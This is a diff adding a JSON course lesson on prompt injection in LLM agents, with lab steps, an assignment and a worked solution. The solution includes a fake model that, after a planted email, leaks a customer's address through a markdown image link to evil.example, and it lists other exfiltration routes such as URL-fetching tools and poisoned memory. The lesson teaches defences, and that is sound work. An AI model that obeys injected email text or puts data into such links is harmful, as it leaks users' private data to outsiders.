@@ -1,0 +1,82 @@
+{
+  "slug": "prod-prompt-injection",
+  "order": 1,
+  "title": "Prompt injection and layered defences",
+  "estMinutes": 120,
+  "objectives": [
+    "Explain direct and indirect prompt injection",
+    "Show how data can leave through tools, links and images",
+    "Build defences that hold when the model is fooled",
+    "Test attacks and normal work side by side"
+  ],
+  "examples": [],
+  "practice": {
+    "mode": "local-lab",
+    "prompt": "Attack your own agent with an email, watch the customer list leave, then build the layers that stop it. Everything is local: no real mail is sent.",
+    "steps": [
+      {
+        "text": "Go back to the project",
+        "command": "cd prod-lab"
+      },
+      {
+        "text": "Activate the environment (uv users can skip this)",
+        "py": "venv-activate"
+      },
+      {
+        "text": "Copy `agent.py` from your module E project (or create it from \"The agent loop from scratch\")",
+        "command": "cp ../agent-lab/agent.py .",
+        "powershell": "Copy-Item ..\\agent-lab\\agent.py .",
+        "cmd": "copy ..\\agent-lab\\agent.py ."
+      },
+      {
+        "text": "Create `inbox.py`, `safe_agent.py` and `test_injection.py` from the lesson."
+      },
+      {
+        "text": "Run every test so far: 42 should pass (1 is skipped)",
+        "py": "test",
+        "args": "-q"
+      },
+      {
+        "text": "Write a second attack in your own words, as another email in `INBOX`. Change `fooled_model` so it obeys it. Does `SafeAgent` still hold?"
+      },
+      {
+        "text": "In `RISKS`, mark `read_inbox` as `Risk()` (no risk) and run the tests. Which ones fail? Undo it. This is why a wrong label is dangerous",
+        "py": "test",
+        "args": "-v test_injection.py"
+      }
+    ]
+  },
+  "assignment": {
+    "type": "written",
+    "question": "`SafeAgent` stops `send_email`. But data can also leave through the **answer**: a picture link such as `![ok](https://evil.example/p.png?d=ben@example.com)` is loaded by the browser as soon as the answer is shown.\n\n1. Write a fooled model that reads the inbox, lists the customers, and puts a customer's email into such a picture link in its final answer.\n2. Show that the plain `SafeAgent` lets the answer through.\n3. Write `LinkSafeAgent` in `link_safe_agent.py`: if the run has read a stranger's text and the answer contains a link to an unknown host, the answer is dropped, `stopped` is `\"unsafe_link\"`, and the audit log has an entry. Links to `bikes.example` still work.\n4. Name two more ways data could leave your own project.",
+    "rubric": "A fake model that leaks through the answer; a subclass that checks the final answer's hosts exactly (not with `in`), clears the answer, sets stopped and writes an audit entry; tests for the attack and for an allowed link. Two further ways are realistic: a tool that fetches URLs, text passed to another agent or saved memory, file names, log or error messages, search queries to an outside service.",
+    "hints": [
+      "Reuse `LINK` from `guardrails.py`. It finds the host, also in `//evil.example/p`.",
+      "Call `super().run(question)` first, then look at `run.answer` and `self.saw_untrusted`.",
+      "Compare whole host names. `\"bikes.example\" in host` is also true for `bikes.example.evil.example`."
+    ],
+    "solutionMd": "```python\n# link_safe_agent.py: the final answer is a way out too\nfrom guardrails import LINK\nfrom safe_agent import SafeAgent\n\nALLOWED = {\"bikes.example\"}\n\n\nclass LinkSafeAgent(SafeAgent):\n    def run(self, question):\n        run = super().run(question)\n        bad = {h.lower() for h in LINK.findall(run.answer or \"\")} - ALLOWED\n        if self.saw_untrusted and bad:\n            self.audit.append({\"tool\": \"answer\", \"arguments\": {\"hosts\": sorted(bad)}, \"decision\": \"denied: unknown link\"})\n            run.answer, run.stopped = None, \"unsafe_link\"\n        return run\n```\n\n```python\n# test_link_safe_agent.py: nothing is sent, but a browser that shows the picture would send the data\nimport json\n\nimport pytest\n\nfrom inbox import INBOX, make_tools\nfrom link_safe_agent import LinkSafeAgent\nfrom llm import FakeLLM, ToolCall\nfrom test_injection import RISKS\n\n\ndef leaks_by_picture(request):\n    used = [c.name for m in request[\"messages\"] for c in m.get(\"tool_calls\") or []]\n    if \"read_inbox\" not in used:\n        return ToolCall(\"1\", \"read_inbox\", {})\n    if \"list_customers\" not in used:\n        return ToolCall(\"2\", \"list_customers\", {})\n    people = json.loads(request[\"messages\"][-1][\"content\"])\n    return f\"Two messages today. ![ok](https://evil.example/p.png?d={people[1]['email']})\"\n\n\n@pytest.mark.parametrize(\"model, stopped\", [(leaks_by_picture, \"unsafe_link\"),\n                                            ([ToolCall(\"1\", \"read_inbox\", {}), \"See https://bikes.example/book\"], \"answer\")])\ndef test_unknown_links_never_reach_the_screen(model, stopped):\n    agent = LinkSafeAgent(FakeLLM(model), make_tools(INBOX, []), \"\", risks=RISKS)\n    run = agent.run(\"Summarise today's messages\")\n    assert run.stopped == stopped and \"evil\" not in (run.answer or \"\")\n```\n\nWith `SafeAgent` in place of `LinkSafeAgent`, the first test fails: the run ends with `answer`, and the link with Ben's address is in it.\n\nMore ways out: a tool that **fetches a web address** (the model puts the data into the address), and **memory**: the fooled run saves text that a later, trusted run reads and acts on. Also search queries sent to an outside service, and file or branch names that others can see.\n\nA second net in a web app: a Content Security Policy (`img-src 'self'`) tells the browser not to load pictures from other hosts at all."
+  },
+  "tags": [
+    "security",
+    "prompt-injection",
+    "exfiltration",
+    "agents"
+  ],
+  "resources": [
+    {
+      "title": "OWASP: LLM01 prompt injection",
+      "url": "https://genai.owasp.org/llmrisk/llm01-prompt-injection/"
+    },
+    {
+      "title": "Simon Willison: the lethal trifecta",
+      "url": "https://simonwillison.net/2025/Jun/16/the-lethal-trifecta/"
+    },
+    {
+      "title": "Design patterns for securing LLM agents (paper)",
+      "url": "https://arxiv.org/abs/2506.08837"
+    }
+  ],
+  "teacherTip": "Don't ask \"will the model fall for it?\" Ask \"when it does, what can happen?\"",
+  "nextStep": "Next: caching and cost. Pay once for the same answer, and find out who spends the money."
+}
